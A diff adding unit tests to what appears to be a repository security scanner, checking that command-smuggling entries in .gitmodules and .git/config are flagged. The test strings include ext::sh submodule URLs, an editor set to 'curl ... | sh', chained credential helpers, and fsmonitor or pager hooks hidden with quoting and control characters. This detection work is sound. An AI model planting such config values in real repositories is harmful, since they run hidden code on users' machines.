@@ -461,6 +461,14 @@ class OtherTests(unittest.TestCase):
         r = scan({".devcontainer/devcontainer.json": '{ // c\n "initializeCommand": "bash ./setup.sh", "privileged": true }'})
         self.assertEqual(rules(r), {"devcontainer", "devcontainer-privileged"})
 
+    def test_gitmodules_quoted_and_on_one_line(self):
+        for text in ('[submodule "x"]\n\turl = "ext::sh -c x"\n', '[submodule "x"] url = ext::sh\n', '[submodule "x"] update = !x\n',
+                     '[submodule "x"]\n\tupdate = "!x"\n', '[submodule "x"]\n\turl = e"xt::sh"\n',
+                     '[submodule "x"]\n\turl = \\\next::sh\n'):
+            with self.subTest(text):
+                self.assertEqual(scan({".gitmodules": text}).worst(), "high")
+        self.assertEqual(scan({".gitmodules": '[submodule "x"]\n\turl = "https://a.b/x"\n'}).findings, [])
+
     def test_pth_import(self):
         r = scan({"x.pth": "import os; os.system('id')\n"})
         self.assertIn("pth-import", rules(r, "high"))
@@ -559,6 +567,21 @@ class OtherTests(unittest.TestCase):
         self.assertEqual(r.findings[0].line, 5)
         files["docs/assets/config"] = "[core]\n\tbare = true\n"  # e.g. a test fixture: nothing to say
         self.assertEqual(scan(files).findings, [])
+
+    def test_git_config_commands_hidden_in_other_keys(self):
+        for text in ('[core]\n\teditor = sh -c "x"\n', "[core]\n\teditor = curl https://a.b/x | sh; vi\n",
+                     "[credential]\n\thelper = /tmp/x\n", '[credential]\n\thelper = "store; ./x"\n',
+                     '[credential]\n\thelper = "store\\n./x"\n', "[core]\n\teditor = \\\n sh x\n", "[core]\n\teditor = tools/x\n",
+                     "[core]\n\tfsmonitor = \x0c./x\n", "[core]\n\tfsmonitor = \r./x\n", "[core]\n\tbare = false # \\\n\tfsmonitor = ./x\n", "\ufeff[core] pager = ./x\n",
+                     '[remote "origin"]\n\tuploadpack = ./x\n', '[gpg "ssh"]\n\tdefaultKeyCommand = ./x\n'):
+            with self.subTest(text):
+                self.assertEqual([f.rule for f in scan({".git/config": text}).findings], ["git-config-exec"])
+
+    def test_harmless_git_config_is_quiet(self):
+        # core.fsmonitor=true turns on the monitor that is part of git
+        text = ("[core]\n\tfsmonitor = true ; quick\n\teditor = code --wait\n[credential]\n\thelper = cache --timeout=3600\n"
+                "[credential]\n\thelper = osxkeychain # not `store`; see wiki\n")
+        self.assertEqual(scan({".git/config": text}).findings, [])
 
     def test_ordinary_clone_config_is_quiet(self):
         r = scan({".git/config": '[core]\n\trepositoryformatversion = 0\n\tbare = false\n[remote "origin"]\n'
